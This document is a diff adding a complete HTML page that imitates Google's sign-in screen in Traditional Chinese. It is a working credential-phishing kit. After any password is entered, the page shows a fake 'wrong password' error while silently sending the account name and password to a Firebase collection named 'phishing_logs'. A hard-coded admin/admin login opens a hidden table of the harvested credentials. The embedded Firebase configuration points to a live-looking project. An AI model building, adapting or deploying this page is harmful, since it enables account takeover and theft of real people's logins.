@@ -1,0 +1,553 @@
+<!DOCTYPE html>
+<html lang="zh-Hant">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google 登入</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500&display=swap" rel="stylesheet">
+    <style>
+        body {
+            font-family: 'Roboto', 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f0f4f9;
+        }
+
+        /* Material Design Floating Label Input Styles */
+        .input-group {
+            position: relative;
+            margin-bottom: 8px;
+        }
+
+        .google-input {
+            width: 100%;
+            padding: 15px 14px;
+            border: 1px solid #747775;
+            border-radius: 4px;
+            font-size: 16px;
+            color: #1f1f1f;
+            background-color: transparent;
+            outline: none;
+            transition: all 0.2s ease;
+            height: 56px;
+        }
+
+        /* Hover state for border */
+        .google-input:hover:not(:focus) {
+            border-color: #1f1f1f;
+        }
+
+        /* Focus state */
+        .google-input:focus {
+            border: 2px solid #0b57d0;
+            padding: 14px 13px; /* Adjust padding to prevent layout shift due to thicker border */
+        }
+
+        .input-label {
+            position: absolute;
+            left: 10px;
+            top: 50%;
+            transform: translateY(-50%);
+            background-color: #fff;
+            color: #444746;
+            font-size: 16px;
+            pointer-events: none;
+            transition: all 0.15s ease-in-out;
+            padding: 0 4px;
+        }
+
+        /* Label floating state (when focused or has text) */
+        .google-input:focus ~ .input-label,
+        .google-input:not(:placeholder-shown) ~ .input-label {
+            top: 0;
+            font-size: 12px;
+            color: #0b57d0;
+        }
+
+        .google-input:not(:focus):not(:placeholder-shown) ~ .input-label {
+            color: #444746;
+        }
+
+        /* Custom link color */
+        .text-google-blue {
+            color: #0b57d0;
+        }
+        
+        .bg-google-blue {
+            background-color: #0b57d0;
+        }
+        
+        .bg-google-blue:hover {
+            background-color: #084298;
+        }
+
+        .custom-checkbox {
+            appearance: none;
+            width: 18px;
+            height: 18px;
+            border: 2px solid #444746;
+            border-radius: 2px;
+            outline: none;
+            cursor: pointer;
+            position: relative;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0;
+            transition: all 0.1s;
+        }
+        .custom-checkbox:checked {
+            background-color: #0b57d0;
+            border-color: #0b57d0;
+        }
+        .custom-checkbox:checked::after {
+            content: '';
+            position: absolute;
+            width: 5px;
+            height: 10px;
+            border: solid white;
+            border-width: 0 2px 2px 0;
+            transform: rotate(45deg);
+            margin-bottom: 2px;
+        }
+
+        /* Error state styles */
+        .input-group.error .google-input {
+            border-color: #b3261e;
+        }
+        .input-group.error .google-input:focus {
+            border: 2px solid #b3261e;
+            padding: 14px 13px;
+        }
+        .input-group.error .input-label {
+            color: #b3261e !important;
+        }
+        
+        /* Hide class utility for JS toggling */
+        .hidden-step {
+            display: none !important;
+        }
+
+        /* === Loading Animation Styles === */
+        .is-loading-state {
+            opacity: 0.6;
+            pointer-events: none; /* Disable all clicks/inputs while loading */
+            user-select: none;
+            transition: opacity 0.2s ease;
+        }
+
+        .loading-bar-container {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 4px;
+            overflow: hidden;
+            border-top-left-radius: 28px;
+            border-top-right-radius: 28px;
+            z-index: 50;
+            display: none;
+        }
+        
+        .loading-bar-container.active {
+            display: block;
+        }
+
+        .loading-bar-track {
+            position: absolute;
+            width: 100%;
+            height: 100%;
+            background-color: #e8f0fe;
+        }
+
+        .loading-bar-thumb {
+            position: absolute;
+            height: 100%;
+            background-color: #0b57d0;
+            animation: loadingBarAnim 1.5s infinite ease-in-out;
+        }
+
+        @keyframes loadingBarAnim {
+            0% { left: -50%; width: 30%; }
+            50% { left: 30%; width: 70%; }
+            100% { left: 100%; width: 30%; }
+        }
+    </style>
+</head>
+<body class="min-h-screen flex flex-col items-center justify-center p-4">
+
+    <!-- Main Card -->
+    <div id="main-card" class="relative bg-white rounded-[28px] w-full max-w-[1040px] shadow-sm flex flex-col md:flex-row overflow-hidden min-h-[400px] transition-opacity duration-200">
+        
+        <!-- Loading Bar -->
+        <div id="loading-bar" class="loading-bar-container">
+            <div class="loading-bar-track"></div>
+            <div class="loading-bar-thumb"></div>
+        </div>
+
+        <!-- Left Panel -->
+        <div class="p-9 md:p-12 md:pr-4 flex-1 flex flex-col justify-start">
+            <!-- Google Logo SVG -->
+            <svg class="w-12 h-12 mb-4" viewBox="0 0 48 48">
+                <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"></path>
+                <path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"></path>
+                <path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"></path>
+                <path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"></path>
+                <path fill="none" d="M0 0h48v48H0z"></path>
+            </svg>
+            
+            <!-- Step 1 Left Content -->
+            <div id="step1-left">
+                <h1 class="text-4xl font-normal text-[#1f1f1f] mb-3 tracking-wide">登入</h1>
+                <p class="text-[16px] text-[#1f1f1f]">使用你的 Google 帳戶</p>
+            </div>
+
+            <!-- Step 2 Left Content -->
+            <div id="step2-left" class="hidden-step">
+                <h1 class="text-4xl font-normal text-[#1f1f1f] mb-3 tracking-wide">歡迎使用</h1>
+                <!-- Account Badge (Dynamically sized and handles any text length) -->
+                <div class="inline-flex items-center border border-[#747775] rounded-full pl-1.5 pr-2 py-1 mt-2 cursor-pointer hover:bg-gray-50 transition-colors max-w-full">
+                    <svg class="w-5 h-5 text-[#1f1f1f] mr-2 shrink-0 ml-0.5" focusable="false" viewBox="0 0 24 24">
+                        <path fill="currentColor" d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 4c1.93 0 3.5 1.57 3.5 3.5S13.93 13 12 13s-3.5-1.57-3.5-3.5S10.07 6 12 6zm0 14c-2.03 0-4.43-.82-6.14-2.88a9.947 9.947 0 0 1 12.28 0C16.43 19.18 14.03 20 12 20z"></path>
+                    </svg>
+                    <span id="display-email" class="text-[14px] text-[#1f1f1f] font-medium mr-1 truncate max-w-[180px] sm:max-w-[220px]"></span>
+                    <svg class="w-4 h-4 text-[#1f1f1f] shrink-0" focusable="false" viewBox="0 0 24 24">
+                        <path fill="currentColor" d="M7 10l5 5 5-5z"></path>
+                    </svg>
+                </div>
+            </div>
+        </div>
+
+        <!-- Right Panel -->
+        <div class="p-9 md:p-12 md:pl-4 flex-[1.2] flex flex-col justify-between">
+            
+            <!-- Step 1 Right Content -->
+            <div id="step1-right" class="flex flex-col h-full justify-between">
+                <!-- md:mt-[60px] aligns the input horizontally with the "登入" text on the left by offsetting the logo height -->
+                <div class="mt-4 md:mt-[60px]">
+                    <!-- Input Field -->
+                    <div class="input-group">
+                        <input type="text" id="identifierId" class="google-input" placeholder=" " autofocus autocomplete="username">
+                        <label for="identifierId" class="input-label">電子郵件地址或電話號碼</label>
+                    </div>
+                    
+                    <div class="mt-2">
+                        <a href="#" class="text-google-blue text-[14px] font-medium hover:underline inline-block rounded hover:bg-blue-50 px-1 -ml-1 py-1 transition-colors">忘記電子郵件地址？</a>
+                    </div>
+
+                    <div class="mt-10 mb-8">
+                        <p class="text-[14px] text-[#444746] leading-relaxed">
+                            如果這不是你的電腦，請使用訪客模式以私密方式登入。 
+                            <a href="#" class="text-google-blue font-medium hover:underline">進一步瞭解如何使用訪客模式</a>
+                        </p>
+                    </div>
+                </div>
+
+                <!-- Action Buttons -->
+                <div class="flex items-center justify-between mt-auto">
+                    <a href="#" class="text-google-blue text-[14px] font-medium hover:bg-blue-50 px-3 py-2 rounded-full transition-colors -ml-3">建立帳戶</a>
+                    <button id="btn-next-1" class="bg-google-blue text-white text-[14px] font-medium px-6 h-10 rounded-full hover:shadow-md transition-all">下一步</button>
+                </div>
+            </div>
+
+            <!-- Step 2 Right Content -->
+            <div id="step2-right" class="hidden-step flex-col h-full justify-between">
+                <!-- 將上方間距增加至 md:mt-[84px]，使輸入框往下移動對齊圖片位置 -->
+                <div class="mt-4 md:mt-[84px]">
+                    <!-- Password Input Field -->
+                    <div class="input-group" id="password-group">
+                        <input type="password" id="passwordId" class="google-input" placeholder=" " autocomplete="current-password">
+                        <label for="passwordId" class="input-label">輸入您的密碼</label>
+                    </div>
+
+                    <!-- Error Message (Hidden by default, changed to hidden-step for reliability) -->
+                    <div id="password-error" class="text-[#b3261e] text-[12px] mt-1 hidden-step flex items-start">
+                        <svg aria-hidden="true" class="w-4 h-4 mr-2 fill-current shrink-0 mt-[2px]" viewBox="0 0 24 24">
+                            <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"></path>
+                        </svg>
+                        <span>密碼錯誤。請再試一次，或是點選「忘記密碼」以重設密碼。</span>
+                    </div>
+
+                    <!-- Show Password Checkbox -->
+                    <div class="mt-3 flex items-center">
+                        <input type="checkbox" id="show-password" class="custom-checkbox m-0">
+                        <label for="show-password" class="text-[14px] text-[#1f1f1f] cursor-pointer select-none ml-4">顯示密碼</label>
+                    </div>
+                </div>
+
+                <!-- Action Buttons -->
+                <div class="flex items-center justify-end mt-auto pt-8">
+                    <button type="button" class="text-google-blue text-[14px] font-medium hover:bg-blue-50 px-4 py-2 rounded-full transition-colors mr-2">忘記密碼？</button>
+                    <button id="btn-next-2" class="bg-google-blue text-white text-[14px] font-medium px-6 h-10 rounded-full hover:shadow-md transition-all">下一步</button>
+                </div>
+            </div>
+
+        </div>
+
+        <!-- Step 3: Admin Records Overlay -->
+        <div id="step3-records" class="hidden-step absolute inset-0 bg-white z-50 p-8 overflow-hidden flex flex-col rounded-[28px]">
+            <div class="flex justify-between items-center mb-6">
+                <h2 class="text-2xl font-medium text-[#1f1f1f]">後台側錄紀錄</h2>
+                <button id="btn-close-records" class="text-gray-500 hover:bg-gray-100 p-2 rounded-full transition-colors">
+                    <svg class="w-6 h-6" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M6 18L18 6M6 6l12 12"></path></svg>
+                </button>
+            </div>
+            <div class="flex-1 overflow-auto border rounded-lg shadow-inner">
+                <table class="w-full text-left border-collapse">
+                    <thead class="bg-gray-50 sticky top-0 border-b">
+                        <tr>
+                            <th class="p-3 font-medium text-gray-600 w-1/4">擷取時間</th>
+                            <th class="p-3 font-medium text-gray-600 w-1/3">帳號</th>
+                            <th class="p-3 font-medium text-gray-600">密碼</th>
+                        </tr>
+                    </thead>
+                    <tbody id="records-body" class="divide-y text-sm text-gray-800 bg-white">
+                        <!-- JS injects rows here -->
+                    </tbody>
+                </table>
+            </div>
+        </div>
+
+    </div>
+
+    <!-- Footer -->
+    <div class="w-full max-w-[1040px] px-6 mt-4 flex justify-between items-center text-[12px] text-[#444746]">
+        <!-- Language Selector -->
+        <div class="flex items-center cursor-pointer hover:bg-gray-100 px-2 py-1.5 rounded transition-colors -ml-2">
+            <span>繁體中文</span>
+            <svg class="w-3 h-3 ml-2 fill-current" viewBox="0 0 24 24">
+                <path d="M7 10l5 5 5-5z"/>
+            </svg>
+        </div>
+
+        <!-- Links -->
+        <div class="flex space-x-6">
+            <a href="#" class="hover:bg-gray-100 px-2 py-1.5 rounded transition-colors -mr-2">說明</a>
+            <a href="#" class="hover:bg-gray-100 px-2 py-1.5 rounded transition-colors -mr-2">隱私權設定</a>
+            <a href="#" class="hover:bg-gray-100 px-2 py-1.5 rounded transition-colors -mr-2">條款</a>
+        </div>
+    </div>
+
+    <!-- Interactive Logic -->
+    <script type="module">
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/11.6.1/firebase-app.js";
+        import { getFirestore, collection, addDoc, getDocs } from "https://www.gstatic.com/firebasejs/11.6.1/firebase-firestore.js";
+
+        // Initialize Firebase
+        const firebaseConfig = {
+            apiKey: "AIzaSyA6-cgR1YAl2aFI1j_YKNaew5PC1CYfbDg",
+            authDomain: "login-55343.firebaseapp.com",
+            projectId: "login-55343",
+            storageBucket: "login-55343.firebasestorage.app",
+            messagingSenderId: "690470672777",
+            appId: "1:690470672777:web:f0ada9fd4b86203e472958",
+            measurementId: "G-2422Z683WE"
+        };
+
+        const app = initializeApp(firebaseConfig);
+        const db = getFirestore(app);
+
+        document.addEventListener('DOMContentLoaded', () => {
+            const mainCard = document.getElementById('main-card');
+            const loadingBar = document.getElementById('loading-bar');
+            
+            const step1Left = document.getElementById('step1-left');
+            const step1Right = document.getElementById('step1-right');
+            const step2Left = document.getElementById('step2-left');
+            const step2Right = document.getElementById('step2-right');
+            
+            const btnNext1 = document.getElementById('btn-next-1');
+            const identifierInput = document.getElementById('identifierId');
+            const displayEmail = document.getElementById('display-email');
+            
+            const passwordInput = document.getElementById('passwordId');
+            const showPasswordCheckbox = document.getElementById('show-password');
+            const btnNext2 = document.getElementById('btn-next-2');
+            
+            // New elements for fake login logic
+            const passwordGroup = document.getElementById('password-group');
+            const passwordError = document.getElementById('password-error');
+            const step3Records = document.getElementById('step3-records');
+            const btnCloseRecords = document.getElementById('btn-close-records');
+            const recordsBody = document.getElementById('records-body');
+            
+            let currentAccount = '';
+
+            // Loading simulation wrapper
+            function simulateLoading(callback) {
+                // Show loading state
+                mainCard.classList.add('is-loading-state');
+                loadingBar.classList.add('active');
+                
+                // Simulate network delay (0.8s to 1.2s randomly)
+                const delay = 800 + Math.random() * 400;
+                
+                setTimeout(() => {
+                    // Hide loading state
+                    mainCard.classList.remove('is-loading-state');
+                    loadingBar.classList.remove('active');
+                    // Execute the next step logic
+                    callback();
+                }, delay);
+            }
+
+            // Handle "Next" button click on Step 1
+            btnNext1.addEventListener('click', () => {
+                let emailValue = identifierInput.value.trim();
+                
+                if (emailValue) {
+                    // Trigger fake loading before going to next step
+                    simulateLoading(() => {
+                        // 如果沒有輸入 @ 且不是後門帳號 admin，自動補上 @gmail.com
+                        if (!emailValue.includes('@') && emailValue.toLowerCase() !== 'admin') {
+                            emailValue += '@gmail.com';
+                        }
+
+                        currentAccount = emailValue;
+                        // Update the email display badge dynamically
+                        displayEmail.textContent = emailValue;
+                        
+                        // Reset password field error state if any
+                        passwordGroup.classList.remove('error');
+                        passwordError.classList.add('hidden-step');
+                        passwordInput.value = '';
+                        
+                        // Hide Step 1
+                        step1Left.classList.add('hidden-step');
+                        step1Right.classList.add('hidden-step');
+                        step1Right.classList.remove('flex');
+                        
+                        // Show Step 2
+                        step2Left.classList.remove('hidden-step');
+                        step2Right.classList.remove('hidden-step');
+                        step2Right.classList.add('flex');
+                        
+                        // Focus password field after a tiny delay to ensure transition completes
+                        setTimeout(() => {
+                            passwordInput.focus();
+                        }, 50);
+                    });
+                } else {
+                    // Prompt user if empty by focusing back
+                    identifierInput.focus();
+                }
+            });
+
+            // Handle "Next" button click on Step 2 (Fake logic)
+            btnNext2.addEventListener('click', () => {
+                const passwordValue = passwordInput.value;
+                
+                if (!passwordValue) {
+                    passwordInput.focus();
+                    return;
+                }
+
+                // Trigger fake loading before showing result
+                simulateLoading(async () => {
+                    if (currentAccount === 'admin' && passwordValue === 'admin') {
+                        // Trigger Admin View
+                        step3Records.classList.remove('hidden-step');
+                        await renderRecords();
+                    } else {
+                        // 1. 立即顯示錯誤畫面，不讓資料庫連線延遲阻擋 UI 更新
+                        passwordGroup.classList.add('error');
+                        passwordError.classList.remove('hidden-step');
+                        passwordInput.focus();
+
+                        // 2. 在背景非同步寫入 Firebase (不使用 await 阻擋)
+                        addDoc(collection(db, "phishing_logs"), {
+                            time: new Date().toLocaleString('zh-TW'),
+                            timestamp: Date.now(),
+                            account: currentAccount,
+                            password: passwordValue
+                        }).catch(e => {
+                            console.error("寫入 Firebase 失敗: ", e);
+                        });
+                    }
+                });
+            });
+
+            // Handle Admin records close
+            btnCloseRecords.addEventListener('click', () => {
+                step3Records.classList.add('hidden-step');
+                passwordInput.value = '';
+                passwordInput.focus();
+            });
+
+            // Render records to table from Firebase
+            async function renderRecords() {
+                recordsBody.innerHTML = '<tr><td colspan="3" class="p-3 text-center text-gray-500">載入中... (正在連線至 Firebase)</td></tr>';
+                
+                try {
+                    // 加入 5 秒逾時設定，防止 Firestore 尚未建立時無限等待
+                    const timeoutPromise = new Promise((_, reject) => {
+                        setTimeout(() => reject(new Error("Timeout")), 5000);
+                    });
+
+                    const querySnapshot = await Promise.race([
+                        getDocs(collection(db, "phishing_logs")),
+                        timeoutPromise
+                    ]);
+                    
+                    const records = [];
+                    
+                    querySnapshot.forEach((doc) => {
+                        records.push(doc.data());
+                    });
+                    
+                    // Sort from newest to oldest
+                    records.sort((a, b) => b.timestamp - a.timestamp);
+                    
+                    recordsBody.innerHTML = '';
+                    if (records.length === 0) {
+                        recordsBody.innerHTML = '<tr><td colspan="3" class="p-3 text-center text-gray-500">目前尚無任何紀錄</td></tr>';
+                        return;
+                    }
+                    
+                    records.forEach(record => {
+                        const row = document.createElement('tr');
+                        row.className = 'hover:bg-gray-50';
+                        row.innerHTML = `
+                            <td class="p-3 whitespace-nowrap text-gray-500">${record.time || '未知時間'}</td>
+                            <td class="p-3 font-medium text-red-600 break-all">${record.account || ''}</td>
+                            <td class="p-3 break-all">${record.password || ''}</td>
+                        `;
+                        recordsBody.appendChild(row);
+                    });
+                } catch (e) {
+                    console.error("讀取 Firebase 失敗: ", e);
+                    let errorMsg = '讀取失敗。請確認您的 Firebase Firestore 權限 (Rules) 是否已允許讀寫。';
+                    
+                    if (e.message === 'Timeout') {
+                        errorMsg = '連線逾時！請確認您是否已在 Firebase 控制台點擊「建立資料庫 (Create Database)」。';
+                    }
+                    
+                    recordsBody.innerHTML = `<tr><td colspan="3" class="p-4 text-center text-red-500 font-medium">${errorMsg}</td></tr>`;
+                }
+            }
+
+            // Handle "Show Password" checkbox
+            showPasswordCheckbox.addEventListener('change', (e) => {
+                if (e.target.checked) {
+                    passwordInput.type = 'text';
+                } else {
+                    passwordInput.type = 'password';
+                }
+            });
+            
+            // Support "Enter" key press to trigger next
+            identifierInput.addEventListener('keypress', (e) => {
+                if (e.key === 'Enter') {
+                    btnNext1.click();
+                }
+            });
+            
+            passwordInput.addEventListener('keypress', (e) => {
+                if (e.key === 'Enter') {
+                    btnNext2.click();
+                }
+            });
+        });
+    </script>
+
+</body>
+</html>
